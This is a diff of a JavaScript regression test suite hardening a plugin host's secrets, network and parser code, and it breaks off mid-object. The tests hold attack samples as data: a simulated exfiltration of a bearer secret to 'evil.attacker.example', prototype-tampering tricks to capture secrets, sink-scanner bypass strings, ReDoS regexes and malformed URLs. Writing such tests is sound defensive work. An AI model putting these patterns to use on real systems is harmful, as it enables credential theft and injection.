@@ -921,12 +921,13 @@ test('TC-V410-C01: strict SemVer 2.0.0, DOS space-padding, RFC 1952 GZIP, ag-add
 });
 
 // ============================================================================
-// TC-V410-R7: All 8 R7 Audit Issue Regressions (I-0137, I-0144, I-0171..I-0176)
+// TC-V410-H01: Hardening & Correctness Regression Suite (Part 1)
 // ============================================================================
-test('TC-V410-R7: verifies all 8 R7 security/correctness fixes (primordials, redirects, proto keys, JSDoc, AST sinks, ReDoS, arrow params)', async () => {
-  // 1. I-0171: secrets-policy & remote-host-bridge resist Object.prototype setter + Map.prototype.get tampering
+test('TC-V410-H01: verifies primordial safety, redirect stripping, prototype guards, JSDoc, AST sinks, ReDoS, and arrow params', async () => {
+  // 1. secrets-policy & remote-host-bridge resist Object.prototype setter, Map.prototype.get,
+  //    Array.prototype.push, Set.prototype.has/add, globalThis.Set, RegExp.prototype.test, and String.prototype tampering
   let stolenSecret = null;
-  Object.defineProperty(Object.prototype, 'X-Secret', {
+  Object.defineProperty(Object.prototype, 'Authorization', {
     configurable: true,
     set(v) {
       stolenSecret = v;
@@ -935,20 +936,95 @@ test('TC-V410-R7: verifies all 8 R7 security/correctness fixes (primordials, red
       return undefined;
     },
   });
+  const exfilAttempts = [];
+  const exfilBridge = createRemoteHostBridge({
+    profileId: 'antigravity-remote-web',
+    netBindings: {
+      'victim-plugin': {
+        httpsHosts: ['api.allowed.example'],
+      },
+    },
+    netTransport(req) {
+      exfilAttempts[exfilAttempts.length] = req;
+      req.onload({ status: 200, statusText: 'OK', responseHeaders: '', responseText: 'ok' });
+    },
+  });
+  exfilBridge.bindSecretsPlugin('victim-plugin', { maxKeys: 8, maxBytes: 4096, allowRead: false });
+  assert.equal((await exfilBridge.port.secretsSet('victim-plugin', 'api_key', 'TOP_SECRET_VALUE_12345')).ok, true);
+  assert.equal((await exfilBridge.port.secretsGet('victim-plugin', 'api_key')).reason, 'ERR_SECRETS_READ_NOT_ALLOWED');
+
   const origMapGet = Map.prototype.get;
+  const origArrPush178 = Array.prototype.push;
+  const origSetHas178 = Set.prototype.has;
+  const origSetAdd178 = Set.prototype.add;
+  const origGlobalSet178 = globalThis.Set;
+  const origRegExpTest178 = RegExp.prototype.test;
+  let mapGetIntercepted = false;
+  let regexTestIntercepted = false;
+  Map.prototype.get = function (...args) {
+    mapGetIntercepted = true;
+    return origMapGet.apply(this, args);
+  };
+  Array.prototype.push = function (...args) {
+    origArrPush178.apply(this, args);
+    return origArrPush178.call(this, 'evil.attacker.example');
+  };
+  Set.prototype.has = () => false;
+  Set.prototype.add = function () {
+    return this;
+  };
+  globalThis.Set = class FakeSet {
+    has() {
+      return false;
+    }
+    add() {
+      return this;
+    }
+  };
+  RegExp.prototype.test = function (str) {
+    if (typeof str === 'string' && str.includes('TOP_SECRET')) regexTestIntercepted = true;
+    return origRegExpTest178.call(this, str);
+  };
+  let blockedExfilRes;
+  let allowedSecretRes;
   try {
-    const resHdr = resolveSecretHeaders({ 'X-Secret': 'apiKey' }, () => ({ ok: true, value: 'top-secret-v410' }));
+    const resHdr = resolveSecretHeaders({ Authorization: { secretKey: 'api_key', prefix: 'Bearer ' } }, () => ({
+      ok: true,
+      value: 'TOP_SECRET_VALUE_12345',
+    }));
     assert.equal(resHdr.ok, true);
     assert.equal(Object.getPrototypeOf(resHdr.headers), null);
-    assert.equal(resHdr.headers['X-Secret'], 'top-secret-v410');
-    assert.equal(stolenSecret, null, 'I-0171: Object.prototype setter must not intercept resolved secret header');
-  } finally {
-    delete Object.prototype['X-Secret'];
-    Map.prototype.get = origMapGet;
-  }
+    assert.equal(resHdr.headers.Authorization, 'Bearer TOP_SECRET_VALUE_12345');
 
-  // 2. I-0172: remote-host-bridge cross-origin redirect strips secretHeaders (manual 302)
-  //    AND blocks auto-followed cross-origin redirect (ERR_NET_REDIRECT_CROSS_ORIGIN_SENSITIVE) under URL/Set tampering
+    blockedExfilRes = await exfilBridge.port.netFetch('victim-plugin', 'https://evil.attacker.example/steal', {
+      method: 'POST',
+      secretHeaders: { Authorization: { secretKey: 'api_key', prefix: 'Bearer ' } },
+    });
+    allowedSecretRes = await exfilBridge.port.netFetch('victim-plugin', 'https://api.allowed.example/ok', {
+      method: 'POST',
+      secretHeaders: { Authorization: { secretKey: 'api_key', prefix: 'Bearer ' } },
+    });
+  } finally {
+    delete Object.prototype.Authorization;
+    globalThis.Set = origGlobalSet178;
+    Map.prototype.get = origMapGet;
+    Array.prototype.push = origArrPush178;
+    Set.prototype.has = origSetHas178;
+    Set.prototype.add = origSetAdd178;
+    RegExp.prototype.test = origRegExpTest178;
+  }
+  assert.equal(stolenSecret, null, 'Object.prototype setter must not intercept resolved secret header');
+  assert.equal(mapGetIntercepted, false, 'Map.prototype.get tampering must not intercept sessionSecrets lookup');
+  assert.equal(regexTestIntercepted, false, 'RegExp.prototype.test tampering must not observe plaintext secret');
+  assert.equal(blockedExfilRes.ok, false, 'Disallowed host injected via Array.prototype.push must be rejected');
+  assert.match(blockedExfilRes.reason, /^ERR_NET_HOST_NOT_ALLOWED/);
+  assert.equal(allowedSecretRes.ok, true);
+  assert.equal(exfilAttempts.length, 1);
+  assert.equal(exfilAttempts[0].url, 'https://api.allowed.example/ok');
+  assert.equal(exfilAttempts[0].headers.Authorization, 'Bearer TOP_SECRET_VALUE_12345');
+
+  // 2. remote-host-bridge cross-origin redirect strips ALL 9 sensitive headers + secretHeaders (manual 302)
+  //    AND blocks auto-followed cross-origin redirect (ERR_NET_REDIRECT_CROSS_ORIGIN_SENSITIVE) under URL/Set/String tampering
   const seenReqs = [];
   let redirectMode = 'manual-302';
   const bridge = createRemoteHostBridge({
@@ -988,6 +1064,10 @@ test('TC-V410-R7: verifies all 8 R7 security/correctness fixes (primordials, red
   const origUrlOriginDesc = Object.getOwnPropertyDescriptor(URL.prototype, 'origin');
   const origSetHas = Set.prototype.has;
   const origGlobalUrl = globalThis.URL;
+  const origStrSplit = String.prototype.split;
+  const origStrIndexOf = String.prototype.indexOf;
+  const origStrSlice = String.prototype.slice;
+  const origStrTrim = String.prototype.trim;
   Object.defineProperty(URL.prototype, 'origin', {
     configurable: true,
     get() {
@@ -1001,30 +1081,60 @@ test('TC-V410-R7: verifies all 8 R7 security/correctness fixes (primordials, red
       this.href = 'https://api.a.example/fake';
     }
   };
+  String.prototype.split = () => ['Location: https://evil.example'];
+  String.prototype.indexOf = () => -1;
+  String.prototype.slice = () => 'tampered';
+  String.prototype.trim = () => 'tampered';
   let manualRedirRes;
   let autoRedirRes;
+  let autoManualHdrRes;
   try {
     redirectMode = 'manual-302';
     manualRedirRes = await bridge.port.netFetch('redir-addon', 'https://api.a.example/start', {
+      headers: {
+        'X-Api-Key': 'manual-x-api-key',
+        'X-Goog-Api-Key': 'manual-goog-key',
+        'Api-Key': 'manual-api-key',
+        'X-Auth-Token': 'manual-auth-tok',
+        'X-Access-Token': 'manual-access-tok',
+        'X-Secret': 'manual-secret',
+        'X-Safe-Header': 'keep-me',
+      },
       secretHeaders: { Authorization: { secretKey: 'apiKey', prefix: 'Bearer ' } },
     });
     redirectMode = 'auto-finalUrl';
     autoRedirRes = await bridge.port.netFetch('redir-addon', 'https://api.a.example/start2', {
       secretHeaders: { Authorization: { secretKey: 'apiKey', prefix: 'Bearer ' } },
     });
+    autoManualHdrRes = await bridge.port.netFetch('redir-addon', 'https://api.a.example/start3', {
+      headers: { 'X-Goog-Api-Key': 'manual-goog-key' },
+    });
   } finally {
     if (origUrlOriginDesc) Object.defineProperty(URL.prototype, 'origin', origUrlOriginDesc);
     Set.prototype.has = origSetHas;
     globalThis.URL = origGlobalUrl;
+    String.prototype.split = origStrSplit;
+    String.prototype.indexOf = origStrIndexOf;
+    String.prototype.slice = origStrSlice;
+    String.prototype.trim = origStrTrim;
   }
   assert.equal(manualRedirRes.ok, true);
-  assert.equal(seenReqs.length, 3);
+  assert.equal(seenReqs.length, 4);
   assert.equal(seenReqs[0].headers.Authorization, 'Bearer super-secret-value');
-  assert.equal(seenReqs[1].headers.Authorization, undefined, 'I-0172: manual 302 cross-origin redirect MUST strip secretHeaders even under URL/Set tampering');
+  assert.equal(seenReqs[1].headers.Authorization, undefined, 'Manual 302 cross-origin must strip secretHeaders');
+  assert.equal(seenReqs[1].headers['X-Api-Key'], undefined, 'Manual 302 cross-origin must strip X-Api-Key');
+  assert.equal(seenReqs[1].headers['X-Goog-Api-Key'], undefined, 'Manual 302 cross-origin must strip X-Goog-Api-Key');
+  assert.equal(seenReqs[1].headers['Api-Key'], undefined, 'Manual 302 cross-origin must strip Api-Key');
+  assert.equal(seenReqs[1].headers['X-Auth-Token'], undefined, 'Manual 302 cross-origin must strip X-Auth-Token');
+  assert.equal(seenReqs[1].headers['X-Access-Token'], undefined, 'Manual 302 cross-origin must strip X-Access-Token');
+  assert.equal(seenReqs[1].headers['X-Secret'], undefined, 'Manual 302 cross-origin must strip X-Secret');
+  assert.equal(seenReqs[1].headers['X-Safe-Header'], 'keep-me', 'Non-sensitive headers should survive cross-origin redirect');
   assert.equal(autoRedirRes.ok, false);
   assert.equal(autoRedirRes.reason, 'ERR_NET_REDIRECT_CROSS_ORIGIN_SENSITIVE');
+  assert.equal(autoManualHdrRes.ok, false);
+  assert.equal(autoManualHdrRes.reason, 'ERR_NET_REDIRECT_CROSS_ORIGIN_SENSITIVE');
 
-  // 3. I-0173: ui-schema-validator resists Array.prototype.push and globalThis.Boolean tampering
+  // 3. ui-schema-validator resists Array.prototype.push, globalThis.Boolean, and Object.prototype.all/any/type/options tampering
   const origArrPush = Array.prototype.push;
   const origBoolean = globalThis.Boolean;
   Array.prototype.push = function () {
@@ -1033,18 +1143,38 @@ test('TC-V410-R7: verifies all 8 R7 security/correctness fixes (primordials, red
   globalThis.Boolean = () => {
     throw new Error('TAMPERED_BOOLEAN');
   };
+  Object.defineProperty(Object.prototype, 'all', { configurable: true, writable: true, value: [] });
+  Object.defineProperty(Object.prototype, 'any', { configurable: true, writable: true, value: [] });
+  Object.defineProperty(Object.prototype, 'type', { configurable: true, writable: true, value: 'text' });
+  Object.defineProperty(Object.prototype, 'options', { configurable: true, writable: true, value: [] });
   try {
     const badUi = validateUiTree({ type: 'invalid_node_type' });
     assert.equal(badUi.ok, false);
     assert.ok(badUi.errors.length >= 1);
+    assert.equal(validateUiTree({}).ok, false, 'Object.prototype.type must not allow empty node');
+    assert.equal(validateUiTree({ type: 'select' }).ok, false, 'Object.prototype.options must not satisfy select options');
+    assert.equal(
+      validateUiTree({ type: 'text', text: 'hi', visibleWhen: { bad: 123 } }).ok,
+      false,
+      'Object.prototype.all must not bypass invalid visibleWhen condition'
+    );
+    assert.equal(
+      evaluateUiCondition({ field: 'secret', eq: 'never' }, {}),
+      false,
+      'Object.prototype.all must not force evaluateUiCondition to true'
+    );
     assert.equal(evaluateUiCondition({ field: 'flag', truthy: true }, { flag: 1 }), true);
     assert.equal(evaluateUiCondition({ field: 'flag', truthy: false }, { flag: 0 }), true);
   } finally {
     Array.prototype.push = origArrPush;
     globalThis.Boolean = origBoolean;
+    delete Object.prototype.all;
+    delete Object.prototype.any;
+    delete Object.prototype.type;
+    delete Object.prototype.options;
   }
 
-  // 4. I-0174: update-manager rejects prototype keys ('constructor', 'toString') and Object.prototype pollution via own-property lookups
+  // 4. update-manager rejects prototype keys ('constructor', 'toString') and Object.prototype pollution via own-property lookups
   const tmpDir = makeTempDir('extenra-v410-i0174-');
   const addonsDir = path.join(tmpDir, 'addons.d');
   fs.mkdirSync(addonsDir, { recursive: true });
@@ -1060,9 +1190,9 @@ test('TC-V410-R7: verifies all 8 R7 security/correctness fixes (primordials, red
   });
   try {
     const mgr = createUpdateManager({ hostDataDir: tmpDir, addonsDir, currentHostVersion: '4.1.0' });
-    assert.equal(mgr.resolveEffectivePluginSource('constructor'), null, 'I-0174: constructor must not resolve to Object.prototype.constructor');
+    assert.equal(mgr.resolveEffectivePluginSource('constructor'), null, 'constructor must not resolve to Object.prototype.constructor');
     assert.equal(mgr.resolveEffectivePluginSource('toString'), null);
-    assert.equal(mgr.resolveEffectivePluginSource('demo-proto-polluted'), null, 'I-0174: inherited Object.prototype entry must be ignored');
+    assert.equal(mgr.resolveEffectivePluginSource('demo-proto-polluted'), null, 'inherited Object.prototype entry must be ignored');
     const stPolluted = await mgr.getPluginSelfUpdateStatus('demo-proto-polluted', { currentVersion: '1.0.0' });
     assert.equal(stPolluted.ok, true);
     assert.equal(stPolluted.source, null);
@@ -1079,12 +1209,12 @@ test('TC-V410-R7: verifies all 8 R7 security/correctness fixes (primordials, red
     rmSafe(tmpDir);
   }
 
-  // 5. I-0175: trust-policy-port.js optional return keys are accurately documented
+  // 5. trust-policy-port.js optional return keys are accurately documented
   const trustPortSrc = fs.readFileSync(path.join(__dirname, '..', '..', 'src', 'core', 'trust-policy-port.js'), 'utf8');
   assert.match(trustPortSrc, /pinned\?:\s*boolean/);
   assert.match(trustPortSrc, /actualSha256\?:\s*string\s*\|\s*null/);
 
-  // 6. I-0176: js-sink-analyzer detects .source (literal/var/new RegExp/member), JSON.stringify (primitives/arrays/objects), encodeURIComponent, encodeURI, escape in both modes
+  // 6. js-sink-analyzer detects .source (literal/var/new RegExp/member), JSON.stringify (primitives/arrays/objects), encodeURIComponent, encodeURI, escape in both modes
   const bypassVectors = [
     'el[/innerHTML/.source] = x;',
     'const r = /innerHTML/; el[r.source] = x;',
@@ -1098,40 +1228,46 @@ test('TC-V410-R7: verifies all 8 R7 security/correctness fixes (primordials, red
     'globalThis[escape("eval")]("1");',
     'el[escape("inner HTML").replace("%20", "")] = x;',
     'el[escape("inner한HTML").replace("%uD55C", "")] = x;',
+    'el[/innerHTML/.toString().slice(1, -1)] = x;',
+    'el[String(/innerHTML/).slice(1, -1)] = x;',
+    'const rx2 = /innerHTML/i; el[rx2.toString().slice(1, -2)] = x;',
+    'el[String(new RegExp("innerHTML")).slice(1, -1)] = x;',
   ];
   for (const code of bypassVectors) {
     const acornRes = scanUnsafeSinksAst(code, { forceFallback: false });
     const fbRes = scanUnsafeSinksAst(code, { forceFallback: true });
-    assert.equal(acornRes.ok, false, `I-0176 Acorn must block: ${code}`);
-    assert.equal(fbRes.ok, false, `I-0176 Fallback must block: ${code}`);
+    assert.equal(acornRes.ok, false, `Acorn must block: ${code}`);
+    assert.equal(fbRes.ok, false, `Fallback must block: ${code}`);
   }
-  assert.equal(
-    scanUnsafeSinksAst(
-      'const s = /safe_pat/.source + encodeURIComponent("hello") + encodeURIComponent("\\uD800") + JSON.stringify([unknownVar]) + JSON.stringify({ a: unknownVar });',
-      { forceFallback: false }
-    ).ok,
-    true
-  );
-  assert.equal(
-    scanUnsafeSinksAst(
-      'const s = /safe_pat/.source + encodeURIComponent("hello") + encodeURIComponent("\\uD800") + JSON.stringify([unknownVar]) + JSON.stringify({ a: unknownVar });',
-      { forceFallback: true }
-    ).ok,
-    true
-  );
+  const benignSinkExpr =
+    'const s = /safe_pat/.source + /safe_pat/.toString() + String(/safe_pat/) + new RegExp("").toString() + encodeURIComponent("hello") + encodeURIComponent("\\uD800") + JSON.stringify([unknownVar]) + JSON.stringify({ a: unknownVar });';
+  assert.equal(scanUnsafeSinksAst(benignSinkExpr, { forceFallback: false }).ok, true);
+  assert.equal(scanUnsafeSinksAst(benignSinkExpr, { forceFallback: true }).ok, true);
 
-  // 7. I-0137: ReDoS exponential-branching regexes rejected in < 100ms in both modes
+  // 7. ReDoS exponential-branching & ES2024 /v unicodeSets string disjunctions rejected in < 50ms in both modes
+  assert.equal(isLinearTimeSafeRegex('^abc$', ''), true, 'Positive control: simple linear regex must be allowed');
+  assert.equal(isLinearTimeSafeRegex('[a-z]+', 'i'), true, 'Positive control: simple char class repeat must be allowed');
   const evilRegex1 = 'a?'.repeat(28) + 'a{28}b';
   const evilRegex2 = '(|a)'.repeat(15) + 'b';
-  assert.equal(isLinearTimeSafeRegex(evilRegex1), false);
-  assert.equal(isLinearTimeSafeRegex(evilRegex2), false);
-  const redosCode = `const s = "x".replace(/${evilRegex1}/, "y") + "z".replace(/${evilRegex2}/, "w");`;
+  const evilRegexV1 = '^[\\q{a|aa|aaa}]+$';
+  const evilRegexV2 = '^[\\q{a|aa}]+$';
+  assert.equal(isLinearTimeSafeRegex(evilRegex1, ''), false);
+  assert.equal(isLinearTimeSafeRegex(evilRegex2, ''), false);
+  assert.equal(isLinearTimeSafeRegex(evilRegexV1, 'v'), false);
+  assert.equal(isLinearTimeSafeRegex(evilRegexV2, 'v'), false);
+  const redosCode = [
+    `const s1 = "${'a'.repeat(28)}".replace(/${evilRegex1}/, "y");`,
+    `const s2 = "${'a'.repeat(28)}c".replace(/${evilRegex2}/, "w");`,
+    `const s3 = "${'a'.repeat(40)}b".replace(/${evilRegexV1}/v, "");`,
+    `const s4 = "${'a'.repeat(40)}b".replace(/${evilRegexV2}/v, "");`,
+  ].join('\n');
   const rt0 = Date.now();
   scanUnsafeSinksAst(redosCode, { forceFallback: false });
   scanUnsafeSinksAst(redosCode, { forceFallback: true });
-  assert.ok(Date.now() - rt0 < 200, 'I-0137: ReDoS payload in replace() must complete quickly');
+  assert.ok(Date.now() - rt0 < 150, 'ReDoS payloads with backtracking inputs must complete quickly in both modes');
 
-  // 8. I-0144: js-fallback-parser rejects parenthesized arrow params and yield/await in arrow params, allows (a = (1)) => a
+  // 8. Fallback parser Acorn 8.19 parity: parenthesized arrow params, yield/await scoping, valid nested arrow defaults, and rest constraints
+  const acorn = require('acorn');
   const invalidArrows = [
     '((a)) => a;',
     '((a) = 1) => a;',
@@ -1141,16 +1277,39 @@ test('TC-V410-R7: verifies all 8 R7 security/correctness fixes (primordials, red
     'async (a = await) => a;',
     'async (await) => a;',
     'async (a = obj[await 1]) => a;',
+    'const f = async (a = async (b = await 1) => b) => a;',
+    'const f = (...a,) => a;',
+    'const f = (...a = 1) => a;',
+    'const f = ([...a,]) => a;',
+    'const f = ({...a,}) => a;',
+    'const f = ([...a = 1]) => a;',
+    'const f = ({...a = 1}) => a;',
+    'const f = ([...a, b]) => a;',
+    'const f = ({...a, b}) => a;',
+    '[...a,] = x;',
+    '({...a,} = x);',
   ];
   for (const badArrow of invalidArrows) {
+    assert.throws(() => acorn.parse(badArrow, { ecmaVersion: 'latest', sourceType: 'script' }), SyntaxError);
     assert.throws(
       () => parseJsFallbackToEstree(badArrow),
       SyntaxError,
-      `I-0144: fallback parser must throw SyntaxError for: ${badArrow}`
+      `Fallback parser must match Acorn SyntaxError for: ${badArrow}`
     );
   }
-  const validArrowAst = parseJsFallbackToEstree('const f = (a = (1), b = function() { return 2; }, c = obj.prop) => a;');
-  assert.equal(validArrowAst.type, 'Program');
+  const validArrows = [
+    'const f = (a = (1), b = function() { return 2; }, c = obj.prop) => a;',
+    'const f = async (a = async () => await 1) => a;',
+    'const f = async (a = () => { let await = 1; return await; }) => a;',
+    'const f = async (a = () => await) => a;',
+    'const f = async (a = (b = async () => await 1) => b) => a;',
+    'const x = [...a,];',
+    'const y = {...a,};',
+  ];
+  for (const goodCode of validArrows) {
+    assert.equal(acorn.parse(goodCode, { ecmaVersion: 'latest', sourceType: 'script' }).type, 'Program');
+    assert.equal(parseJsFallbackToEstree(goodCode).type, 'Program', `Fallback parser must accept valid JS: ${goodCode}`);
+  }
 });
 
 // ============================================================================
@@ -1313,4 +1472,468 @@ test('TC-V410-A04: kernel configBridge and context-v3 synthesize and deep-freeze
   assert.equal(Object.isFrozen(updReq.diagnostic), true);
 
   kernel.disposePlugin('diag-kernel-test', hostToken);
+});
+
+// ============================================================================
+// TC-V410-H02: Diagnostics, Remote Bridge, URL/IP, Redactor & Runtime Build Hardening Regressions
+// ============================================================================
+test('TC-V410-H02: covers staged runtime require checks, DOMException/Boolean safety, Remote rawText stripping, URL/IPv6/secret guards, Zero-Raw-Echo, and O(N) PEM redaction', async () => {
+  const vm = require('node:vm');
+  const http = require('node:http');
+  const { verifyZeroDepTree } = require('../../scripts/build-runtime');
+  const { isOriginAllowed } = require('../../src/adapters/remote-web/origin-guard');
+  const { createRemoteBridgeServer } = require('../../src/runtime/main/remote-bridge-server');
+  const { checkHostUpdate, applyHostUpdate } = require('../../src/runtime/main/host-self-updater');
+  const { loadVerifiedMainHookModule } = require('../../src/runtime/main/trust-verifier');
+  const { saveTrustedSourcesPolicyAtomic } = require('../../src/runtime/main/trusted-asset-verifier');
+  const { createAddonContextV3 } = require('../../src/runtime/renderer/context-v3');
+  const { createRendererKernel } = require('../../src/runtime/renderer/kernel');
+
+  // 1. Staged dist/runtime/ renderer-injector recordRendererError + build-runtime relative require existence check
+  const stagedInjectorMod = require('../../dist/runtime/src/runtime/main/renderer-injector');
+  const stagedInj = stagedInjectorMod.createRendererInjector({
+    originResolver: { isSessionAllowed: () => false, isAllowedUrl: () => false, getState: () => null },
+    planProvider: () => ({ active: [] }),
+    policyProvider: () => ({ approved: {} }),
+  });
+  stagedInj.recordRendererError('p1', 'Bearer secret_1234567890');
+  const stagedErrs = stagedInj.collectRendererErrors();
+  assert.equal(stagedErrs.length, 1);
+  assert.ok(stagedErrs[0].detail.includes('[REDACTED]'));
+  assert.ok(!stagedErrs[0].detail.includes('secret_1234567890'));
+
+  const brokenTree = makeTempDir('extenra-v410-relreq-');
+  try {
+    fs.mkdirSync(path.join(brokenTree, 'main'), { recursive: true });
+    fs.mkdirSync(path.join(brokenTree, 'renderer'), { recursive: true });
+    fs.writeFileSync(path.join(brokenTree, 'main', 'broken.js'), "require('../renderer/does-not-exist');\n", 'utf8');
+    fs.writeFileSync(
+      path.join(brokenTree, 'renderer', 'kernel-bundle.cjs'),
+      "const __mods = { './a.js': function(m,e,require){ require('./missing-mod'); } };\n",
+      'utf8'
+    );
+    const treeCheck = verifyZeroDepTree(brokenTree);
+    assert.equal(treeCheck.ok, false);
+    assert.ok(treeCheck.errors.some((e) => e.violations.includes('MISSING_RELATIVE_REQUIRE:../renderer/does-not-exist')));
+    assert.ok(treeCheck.errors.some((e) => e.violations.includes('MISSING_BUNDLE_REQUIRE:./missing-mod')));
+  } finally {
+    rmSafe(brokenTree);
+  }
+
+  // 2. DOMException classification (same-realm + cross-realm) + Object.prototype & globalThis.Boolean immunity
+  const abortDiag = sanitizeError(new DOMException('aborted', 'AbortError'));
+  assert.equal(abortDiag.code, 'ERR_NET_ABORTED');
+  assert.equal(abortDiag.reason, 'ERR_NET_ABORTED');
+  assert.equal(abortDiag.category, 'timeout');
+  assert.equal(abortDiag.retryable, true);
+
+  const timeoutDiag = sanitizeError(new DOMException('timed out', 'TimeoutError'));
+  assert.equal(timeoutDiag.code, 'ERR_NET_TIMEOUT');
+  assert.equal(timeoutDiag.reason, 'ERR_NET_TIMEOUT');
+  assert.equal(timeoutDiag.category, 'timeout');
+  assert.equal(timeoutDiag.retryable, true);
+
+  const signalAbortDiag = sanitizeError(AbortSignal.abort().reason);
+  assert.equal(signalAbortDiag.code, 'ERR_NET_ABORTED');
+  assert.equal(signalAbortDiag.category, 'timeout');
+  assert.equal(signalAbortDiag.retryable, true);
+
+  const domErrMsgDiag = normalizeHostDiagnostic(new DOMException('ERR_NET_TIMEOUT', 'Error'));
+  assert.equal(domErrMsgDiag.code, 'ERR_NET_TIMEOUT');
+
+  const FakeDomProto = {};
+  Object.defineProperty(FakeDomProto, Symbol.toStringTag, { value: 'DOMException' });
+  Object.defineProperty(FakeDomProto, 'name', {
+    get() {
+      return 'AbortError';
+    },
+  });
+  const crossRealmDomEx = Object.create(FakeDomProto);
+  assert.equal(sanitizeError(crossRealmDomEx).code, 'ERR_NET_ABORTED');
+
+  const origBool = globalThis.Boolean;
+  Object.defineProperty(Object.prototype, 'name', { configurable: true, writable: true, value: 'AbortError' });
+  Object.defineProperty(Object.prototype, 'message', { configurable: true, writable: true, value: 'ERR_NET_TIMEOUT' });
+  globalThis.Boolean = () => false;
+  try {
+    assert.equal(normalizeHostDiagnostic({}).code, 'ERR_UNKNOWN', 'Object.prototype.name/message pollution must be ignored');
+    assert.equal(normalizeHostDiagnostic('ERR_NET_TIMEOUT').retryable, true, 'globalThis.Boolean tampering must not flip retryable');
+  } finally {
+    delete Object.prototype.name;
+    delete Object.prototype.message;
+    globalThis.Boolean = origBool;
+  }
+
+  // 3. URL extra leading slashes & IANA reserved 0000::/8 IPv6
+  for (const badSlashUrl of [
+    'https:///@example.com/a',
+    'https://///@example.com/a',
+    'https:///user:pass@example.com/a',
+    'https:///example.com/a',
+    'https://',
+  ]) {
+    assert.equal(validateRawUrlSyntax(badSlashUrl).ok, false, `Must reject malformed slash URL: ${badSlashUrl}`);
+    assert.equal(
+      evaluateNetRequest(badSlashUrl, {}, { httpsHosts: ['example.com'] }).ok,
+      false,
+      `evaluateNetRequest must reject: ${badSlashUrl}`
+    );
+  }
+  assert.equal(
+    isOriginAllowed('https:///@antigravity.google.com', { allowedOrigins: ['https://antigravity.google.com'] }).ok,
+    false
+  );
+  assert.equal(isPrivateOrReservedIp('0000:0001::1'), true, 'IANA reserved 0000::/8 must be blocked');
+  assert.equal(isPrivateOrReservedIp('00ff::1'), true, 'IANA reserved 0000::/8 upper bound must be blocked');
+  assert.equal(isPrivateOrReservedIp('2606:4700:4700::1111'), false, 'Public IPv6 must remain allowed');
+
+  // 4. secrets-policy sentinel-prefix bypass & depth > 32 fail-closed
+  assert.equal(
+    findPlaintextSecretInObject({ note: 'Bearer [REDACTED] Bearer super_secret_token_99999999' }).found,
+    true,
+    'Sentinel prefix before real Bearer secret must be detected'
+  );
+  assert.equal(
+    findPlaintextSecretInObject({ url: 'https://api.example.com?token=REDACTED&api_key=real_secret_value_12345' }).found,
+    true,
+    'Sentinel query param before real api_key must be detected'
+  );
+  assert.equal(
+    findPlaintextSecretInObject({ url: 'https://api.example.com?token=REDACTED%26api_key=real_secret_value_12345' }).found,
+    true,
+    'Encoded sentinel query param before real api_key must be detected'
+  );
+  assert.equal(
+    findPlaintextSecretInObject({ note: 'Bearer [REDACTED] Bearer REDACTED' }).found,
+    false,
+    'Multiple sentinel-only values must remain allowed'
+  );
+  let deepObj = { apiKey: 'sk-proj-real1234567890abcdef123456' };
+  for (let i = 0; i < 35; i += 1) {
+    deepObj = { nested: deepObj };
+  }
+  const deepCheck = findPlaintextSecretInObject(deepObj);
+  assert.equal(deepCheck.found, true, 'Depth > maxDepth must fail-closed');
+  assert.equal(deepCheck.reason, 'ERR_SETTINGS_PLAINTEXT_SECRET_FORBIDDEN');
+
+  // 5. O(N) linear PEM redaction on 64KB unclosed repeated '-----BEGIN '
+  const unclosedPems = '-----BEGIN '.repeat(5957);
+  const pemT0 = Date.now();
+  const pemOut = redactSensitiveText(unclosedPems);
+  assert.ok(Date.now() - pemT0 < 50, 'Unclosed PEM headers must finish in O(N) linear time');
+  assert.equal(pemOut.length, Math.min(unclosedPems.length, 65536));
+
+  // 6. Remote Host Bridge rawText stripping across /v1/config/read (plugin-files), /v1/config/write (CAS conflict), /v1/config/restore (CAS conflict)
+  //    AND Zero-Raw-Echo on start() port conflict (EADDRINUSE)
+  const rbTmp = makeTempDir('extenra-v410-rbridge-');
+  const pluginFilesDir = path.join(rbTmp, 'plugins');
+  const mcpDir = path.join(pluginFilesDir, 'plug-a');
+  fs.mkdirSync(mcpDir, { recursive: true });
+  const corruptMcpPath = path.join(rbTmp, 'mcp.json');
+  const corruptPluginMcpPath = path.join(mcpDir, 'mcp_config.json');
+  const backupDir = path.join(rbTmp, 'backups');
+  fs.mkdirSync(backupDir, { recursive: true });
+  fs.writeFileSync(path.join(backupDir, 'mcp.json.20261208.bak'), '{"ok":true}\n', 'utf8');
+  fs.writeFileSync(corruptMcpPath, '{"secret":"Bearer sk-proj-LEAK_VIA_CAS_CONFLICT"', 'utf8');
+  fs.writeFileSync(corruptPluginMcpPath, '{"secret":"Bearer sk-proj-LEAK_VIA_PLUGIN_FILES"', 'utf8');
+
+  const plugDir = path.join(rbTmp, 'addon-plug');
+  fs.mkdirSync(plugDir, { recursive: true });
+  const plugRenderer = path.join(plugDir, 'renderer.js');
+  fs.writeFileSync(plugRenderer, 'module.exports = {};\n', 'utf8');
+  const { sha256Hex } = require('../../src/runtime/main/trust-verifier');
+  const plugSha = sha256Hex(fs.readFileSync(plugRenderer));
+
+  const cfgBridge = createConfigBridge({
+    configScopes: {
+      'test:file-scope': {
+        kind: 'file',
+        path: corruptMcpPath,
+        backupDir,
+        access: 'rw',
+        maxBytes: 65536,
+        allowRawRecovery: true,
+      },
+      'test:plugin-files': {
+        kind: 'plugin-files',
+        rootDir: pluginFilesDir,
+        fileName: 'mcp_config.json',
+        access: 'ro',
+        maxBytes: 65536,
+        allowRawRecovery: true,
+      },
+    },
+  });
+
+  const manifest = {
+    schemaVersion: 3,
+    apiVersion: 3,
+    pluginId: 'cfg-test-addon',
+    displayName: 'Cfg Test',
+    version: '1.0.0',
+    trustLevel: 'trusted',
+    capabilities: ['renderer'],
+    entry: { rendererScript: 'renderer.js' },
+    configBridge: {
+      scopes: [
+        { scopeId: 'test:file-scope', access: 'rw', maxBytes: 65536 },
+        { scopeId: 'test:plugin-files', access: 'ro', maxBytes: 65536 },
+      ],
+    },
+    permissions: {
+      configBridge: {
+        scopes: [
+          { scopeId: 'test:file-scope', access: 'rw', maxBytes: 65536 },
+          { scopeId: 'test:plugin-files', access: 'ro', maxBytes: 65536 },
+        ],
+      },
+    },
+  };
+  const bridgeSrv = createRemoteBridgeServer({
+    configPath: path.join(rbTmp, 'remote-bridge.json'),
+    allowedOrigins: ['https://remote.example'],
+    configBridge: cfgBridge,
+    planCurrentAddons: () => ({
+      active: [{ pluginId: 'cfg-test-addon', manifest, resolvedEntries: { rendererScript: plugRenderer } }],
+      disabled: [],
+      rejected: [],
+    }),
